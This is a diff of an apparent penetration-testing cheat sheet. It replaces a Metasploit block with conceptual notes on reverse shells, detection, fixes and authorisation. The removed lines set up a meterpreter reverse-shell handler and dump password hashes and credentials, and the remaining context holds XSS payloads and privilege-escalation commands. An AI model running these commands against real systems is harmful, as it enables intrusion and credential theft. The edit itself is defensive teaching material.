@@ -30,21 +30,13 @@ javascript:alert(1)
 <svg onload=alert(1)>
 
 # ── METASPLOIT ────────────────────────────────────────────
-msfconsole
-search type:exploit platform:windows
-use exploit/multi/handler
-set PAYLOAD windows/x64/meterpreter/reverse_tcp
-set LHOST 0.0.0.0
-set LPORT 4444
-run
-
-# Meterpreter commands
-sysinfo; getuid; getsystem    # System info and privilege escalation
-upload /local/file /remote/   # Upload file
-download /remote/file /local/ # Download file
-shell                          # Drop to OS shell
-hashdump                       # Dump password hashes
-run post/windows/gather/credentials/credential_collector
+# Concept only — practise on TryHackMe / Hack The Box rooms or your own lab VM.
+# Exploit → payload → handler. A reverse shell makes the target connect OUT
+#   to the tester, because outbound traffic is usually allowed.
+# Detect: unusual outbound connections from servers; web or Office apps
+#   starting shells; EDR alerts.
+# Fix: egress filtering, least privilege, patching.
+# Only test systems you own or have written permission to test.
 
 # ── LINUX PRIVILEGE ESCALATION ────────────────────────────
 sudo -l                                    # Sudo permissions
